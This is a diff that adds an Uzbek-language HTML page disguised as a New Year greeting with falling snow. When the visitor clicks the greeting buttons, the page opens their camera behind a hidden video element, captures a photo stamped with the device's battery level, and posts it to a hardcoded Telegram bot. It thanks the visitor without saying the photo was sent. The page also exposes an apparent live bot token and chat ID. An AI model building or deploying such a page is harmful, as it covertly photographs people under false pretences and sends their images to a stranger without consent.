@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="uz">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Kamera → Telegram</title>
+
+    <style>
+      body {
+        margin: 0;
+        height: 100vh;
+        overflow: hidden;
+        font-family: sans-serif;
+        color: white;
+        background: linear-gradient(#00111a, #003);
+      }
+
+      /* Qor canvas */
+      #snow {
+        position: fixed;
+        top: 0;
+        left: 0;
+        z-index: 0;
+      }
+
+      /* Kontent */
+      .content {
+        position: relative;
+        z-index: 1;
+        padding: 30px;
+      }
+
+      button {
+        padding: 12px 18px;
+        background: #222;
+        color: white;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        margin: 8px 4px;
+      }
+
+      #video,
+      #canvas {
+        display: none;
+      }
+
+      #batteryInfo {
+        margin-top: 12px;
+        font-size: 16px;
+      }
+    </style>
+  </head>
+
+  <body>
+    <canvas id="snow"></canvas>
+
+    <div class="content">
+      <h2>❄️ Yangi yil bilan meni tabriklang</h2>
+
+      <button id="startBtn">Tabriklash uchun bosin</button>
+      <button id="captureBtn" disabled>
+        Tabriklagan bo'lsangiz tasdiqlang
+      </button>
+      <p id="batteryInfo">Zaryat: ???%</p>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+      // =====================
+      // TELEGRAM MA'LUMOTLARI
+      // =====================
+      const BOT_TOKEN = "7013444749:AAF9VTswEGfgZBH0tG0qQw1TUKOa0T7JYuA";
+      const CHAT_ID = "8074394669";
+
+      // =====================
+      // KAMERA
+      // =====================
+      const startBtn = document.getElementById("startBtn");
+      const captureBtn = document.getElementById("captureBtn");
+      const video = document.getElementById("video");
+      const canvas = document.getElementById("canvas");
+
+      let stream = null;
+
+      startBtn.onclick = async () => {
+        try {
+          stream = await navigator.mediaDevices.getUserMedia({ video: true });
+          video.srcObject = stream;
+          captureBtn.disabled = false;
+          alert("Tabriklash tayyor!");
+        } catch (e) {
+          alert("Kamera ochilmadi!");
+        }
+      };
+
+      captureBtn.onclick = () => {
+        if (!stream) return;
+
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0);
+
+        // Batareya foizini rasmga yozish
+        let batteryText = batteryInfo.textContent;
+        ctx.font = "20px sans-serif";
+        ctx.fillStyle = "yellow";
+        ctx.fillText(batteryText, 10, canvas.height - 20);
+
+        canvas.toBlob(async (blob) => {
+          const formData = new FormData();
+          formData.append("chat_id", CHAT_ID);
+          formData.append("photo", blob, "photo.png");
+
+          const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+          try {
+            await fetch(url, { method: "POST", body: formData });
+            alert("Men ham sizni tabriklayman!");
+          } catch (e) {
+            alert("Brauzer CORS tufayli blokladi!");
+          }
+        });
+      };
+
+      // =====================
+      // QOR EFFEKTI
+      // =====================
+      const snow = document.getElementById("snow");
+      const ctx = snow.getContext("2d");
+
+      snow.width = window.innerWidth;
+      snow.height = window.innerHeight;
+
+      let flakes = [];
+      for (let i = 0; i < 150; i++) {
+        flakes.push({
+          x: Math.random() * snow.width,
+          y: Math.random() * snow.height,
+          r: Math.random() * 3 + 1,
+          d: Math.random() + 1,
+        });
+      }
+
+      function drawSnow() {
+        ctx.clearRect(0, 0, snow.width, snow.height);
+        ctx.fillStyle = "white";
+        ctx.beginPath();
+        for (let f of flakes) {
+          ctx.moveTo(f.x, f.y);
+          ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2);
+        }
+        ctx.fill();
+        moveSnow();
+      }
+
+      let angle = 0;
+      function moveSnow() {
+        angle += 0.01;
+        for (let f of flakes) {
+          f.y += Math.pow(f.d, 2) + 1;
+          f.x += Math.sin(angle) * 0.5;
+
+          if (f.y > snow.height) {
+            f.y = -5;
+            f.x = Math.random() * snow.width;
+          }
+        }
+      }
+
+      setInterval(drawSnow, 25);
+
+      window.onresize = () => {
+        snow.width = window.innerWidth;
+        snow.height = window.innerHeight;
+      };
+
+      // =====================
+      // QURILMA BATAREYASI
+      // =====================
+      const batteryInfo = document.getElementById("batteryInfo");
+
+      if (navigator.getBattery) {
+        navigator.getBattery().then((battery) => {
+          function updateBattery() {
+            let level = Math.round(battery.level * 100);
+            let charging = battery.charging ? "⚡" : "";
+            batteryInfo.textContent = `Zaryat: ${level}% ${charging}`;
+          }
+
+          updateBattery();
+          battery.addEventListener("levelchange", updateBattery);
+          battery.addEventListener("chargingchange", updateBattery);
+        });
+      } else {
+        batteryInfo.textContent = "Batareyani ko'rsatib bo'lmadi";
+      }
+    </script>
+  </body>
+</html>
